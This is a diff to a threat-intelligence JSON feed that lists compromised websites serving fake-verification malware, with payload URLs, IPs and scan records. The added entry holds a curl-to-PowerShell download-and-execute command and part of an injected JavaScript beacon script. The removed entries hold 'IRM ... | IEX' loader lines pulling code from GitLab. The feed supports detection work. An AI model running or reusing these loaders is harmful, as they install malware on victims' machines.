@@ -1,5 +1,53 @@
 [
   {
+    "UrlDomain": "kohlshop.us",
+    "DeliveryUrl": [
+      "gldenllc.com",
+      "whatsjsme.com",
+      "document.head.appendchild"
+    ],
+    "PayloadUrl": [
+      "https://whatsjsme.com",
+      "https://gldenllc.com/epu8z"
+    ],
+    "IP": [
+      "104.21.32.1"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://whatsjsme.com/e.js?_=1797422929966",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/e.js?_=1797422929968",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=visit&amp;note=&amp;page=https%3a%2f%2fkohlshop.us%2f&amp;ref=&amp;_=1797422931336",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=visit&amp;note=&amp;page=https%3a%2f%2fkohlshop.us%2f&amp;ref=&amp;_=1797422931371",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=click&amp;note=&amp;page=https%3a%2f%2fkohlshop.us%2f&amp;ref=&amp;_=1797422936996",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"https://whatsjsme[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\",
+      "https://whatsjsme.com"
+    ],
+    "ReportId": "cmxq37luo01550omlynvplhua",
+    "ScannedAt": "2026-12-16T12:09:01.354000+00:00"
+  },
+  {
     "UrlDomain": "whitestone.com.az",
     "DeliveryUrl": [
       "1trues.com"
@@ -4129,95 +4177,5 @@
     ],
     "ReportId": "cmxnatu1y0npi0omll149mjgn",
     "ScannedAt": "2026-12-14T13:18:57.118000+00:00"
-  },
-  {
-    "UrlDomain": "www.casalivecz.it",
-    "DeliveryUrl": [
-      "likingdropout.site"
-    ],
-    "PayloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "IP": [
-      "89.46.105.53"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "ReportId": "cmxn8yoyu0m2f0omlhspyafa1",
-    "ScannedAt": "2026-12-14T12:26:44.551000+00:00"
-  },
-  {
-    "UrlDomain": "aemt.com.br",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "IP": [
-      "162.241.61.238"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "ReportId": "cmxn8rrmh0lpi0omlnxak9ngw",
-    "ScannedAt": "2026-12-14T12:21:21.400000+00:00"
-  },
-  {
-    "UrlDomain": "www.duamedica.it",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "IP": [
-      "89.46.105.29"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "ReportId": "cmxn8k5ap0ldx0omlazio98sv",
-    "ScannedAt": "2026-12-14T12:15:25.902000+00:00"
-  },
-  {
-    "UrlDomain": "www.torrebarone.it",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "IP": [
-      "89.46.105.59"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "ReportId": "cmxn8ivhf0l8a0omlyx0khfmr",
-    "ScannedAt": "2026-12-14T12:14:26.582000+00:00"
   }
 ]
